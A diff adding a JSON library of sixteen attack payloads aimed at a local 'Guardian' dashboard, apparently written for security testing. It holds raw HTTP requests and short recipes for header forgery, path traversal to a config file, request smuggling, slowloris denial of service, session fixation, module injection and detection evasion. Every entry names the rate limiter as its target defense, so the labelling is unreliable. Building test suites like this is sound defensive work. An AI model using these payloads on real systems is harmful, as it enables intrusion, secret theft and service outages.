@@ -1,0 +1,149 @@
+{
+  "surface": "guardian-abuse",
+  "payloads": [
+    {
+      "id": "GA-001",
+      "name": "auth-header-forge",
+      "category": "auth-bypass",
+      "payload": "GET /api/admin/config HTTP/1.1\nHost: your-machine:${process.env.PORT || 3000}\nAuthorization: Bearer [REDACTED]\nX-Forwarded-For: 127.0.0.1\nX-Real-IP: 127.0.0.1",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["auth-bypass", "header-forge", "token"]
+    },
+    {
+      "id": "GA-002",
+      "name": "rate-limit-header-manipulation",
+      "category": "rate-limit-evasion",
+      "payload": "Send requests with rotating X-Forwarded-For headers: 10.x.x.x, 10.x.x.x, 10.x.x.x... to appear as different clients and bypass per-IP rate limiting on the Guardian dashboard.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["rate-limit", "ip-rotation", "header-spoof"]
+    },
+    {
+      "id": "GA-003",
+      "name": "websocket-upgrade-bypass",
+      "category": "protocol-abuse",
+      "payload": "GET /api/terminal HTTP/1.1\nUpgrade: websocket\nConnection: Upgrade\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\nOrigin: http://localhost:PORT WebSocket upgrade to terminal endpoint bypassing REST authentication middleware.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["websocket", "protocol-upgrade", "auth-bypass"]
+    },
+    {
+      "id": "GA-004",
+      "name": "path-traversal-guardian-files",
+      "category": "path-traversal",
+      "payload": "GET /api/files/../../openclaw.json HTTP/1.1\nGET /api/files/..%2F..%2Fopenclaw.json HTTP/1.1\nGET /api/files/....//....//openclaw.json HTTP/1.1",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["path-traversal", "dot-dot-slash", "url-encoding"]
+    },
+    {
+      "id": "GA-005",
+      "name": "http-method-override",
+      "category": "auth-bypass",
+      "payload": "POST /api/admin/restart HTTP/1.1\nX-HTTP-Method-Override: DELETE\nX-Method-Override: PUT\nX-HTTP-Method: PATCH\n\nAttempt method override to access admin endpoints that only check for specific HTTP methods.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["method-override", "http-verb", "access-control"]
+    },
+    {
+      "id": "GA-006",
+      "name": "slowloris-connection-exhaustion",
+      "category": "dos",
+      "payload": "Open 1000 connections to Guardian port 18790. Send partial HTTP headers very slowly (one byte per 10 seconds) to each. Keep connections alive indefinitely to exhaust connection pool and deny service to legitimate users.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["slowloris", "connection-exhaustion", "dos"]
+    },
+    {
+      "id": "GA-007",
+      "name": "cors-origin-spoof",
+      "category": "cors-abuse",
+      "payload": "POST /api/command HTTP/1.1\nOrigin: http://localhost:PORT http://localhost:PORT application/json\n\n{\"command\": \"dump-config\", \"target\": \"all\"}",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["cors", "origin-spoof", "referer"]
+    },
+    {
+      "id": "GA-008",
+      "name": "session-fixation",
+      "category": "session-abuse",
+      "payload": "Set-Cookie: session=attacker-known-session-id-12345; Path=/; HttpOnly\n\nForce a known session ID before the admin authenticates, then use the same session ID to access the authenticated session.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["session-fixation", "cookie", "auth-hijack"]
+    },
+    {
+      "id": "GA-009",
+      "name": "api-parameter-pollution",
+      "category": "parameter-abuse",
+      "payload": "POST /api/agent/query HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\ntier=T2&tier=T4&clearance=restricted&clearance=unrestricted&action=read&target=vault\n\nHTTP parameter pollution to bypass tier checks by sending duplicate parameters.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["parameter-pollution", "duplicate-params", "tier-bypass"]
+    },
+    {
+      "id": "GA-010",
+      "name": "content-type-confusion",
+      "category": "protocol-abuse",
+      "payload": "POST /api/command HTTP/1.1\nContent-Type: text/xml\n\n<?xml version=\"1.0\"?><command><action>read-config</action><target>openclaw.json</target><auth>bypass</auth></command>\n\nSend XML body to JSON endpoint hoping for parser confusion.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["content-type", "parser-confusion", "xml"]
+    },
+    {
+      "id": "GA-011",
+      "name": "chunk-encoding-smuggling",
+      "category": "protocol-abuse",
+      "payload": "POST /api/command HTTP/1.1\nTransfer-Encoding: chunked\nContent-Length: 5\n\n0\r\n\r\nGET /api/admin/secrets HTTP/1.1\r\nHost: your-machine\r\n\r\n\nHTTP request smuggling via conflicting Content-Length and Transfer-Encoding.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["request-smuggling", "chunked-encoding", "cl-te"]
+    },
+    {
+      "id": "GA-012",
+      "name": "tailscale-ip-spoof",
+      "category": "auth-bypass",
+      "payload": "Craft request with headers claiming to originate from Tailscale network:\nX-Forwarded-For: YOUR_TAILSCALE_IP\nX-Tailscale-User: adam@[COMPANY]\nTailscale-User-Login: adam\nTailscale-User-Name: [OWNER] [OWNER]",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["tailscale-spoof", "ip-spoof", "identity-claim"]
+    },
+    {
+      "id": "GA-013",
+      "name": "guardian-module-injection",
+      "category": "code-injection",
+      "payload": "POST /api/module/load HTTP/1.1\nContent-Type: application/json\n\n{\"module\": \"../../../tmp/malicious-module.js\", \"autostart\": true}\n\nAttempt to load an arbitrary module into the Guardian process.",
+      "target_defense": "rate-limiter",
+      "severity": "HIGH",
+      "tags": ["module-injection", "code-load", "path-traversal"]
+    },
+    {
+      "id": "GA-014",
+      "name": "cert-path-manipulation",
+      "category": "tls-abuse",
+      "payload": "Attempt TLS connection to Guardian with a certificate whose CN matches your-machine but is self-signed. If certificate pinning is not enforced, the connection succeeds and API access is granted.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["tls", "certificate", "self-signed", "pinning"]
+    },
+    {
+      "id": "GA-015",
+      "name": "rate-limit-reset-race",
+      "category": "rate-limit-evasion",
+      "payload": "Monitor rate limit headers (X-RateLimit-Reset). Send burst of 100 requests timed to arrive exactly at the rate limit window reset boundary, exploiting off-by-one in window calculations.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["rate-limit", "timing", "window-boundary"]
+    },
+    {
+      "id": "GA-016",
+      "name": "anomaly-module-bypass",
+      "category": "evasion",
+      "payload": "Send requests that exactly mimic normal Guardian traffic patterns (same User-Agent, timing, endpoints) but include malicious payloads in rarely-inspected fields like Cookie, Accept-Language, or custom X- headers.",
+      "target_defense": "rate-limiter",
+      "severity": "MEDIUM",
+      "tags": ["anomaly-evasion", "mimicry", "header-hiding"]
+    }
+  ]
+}
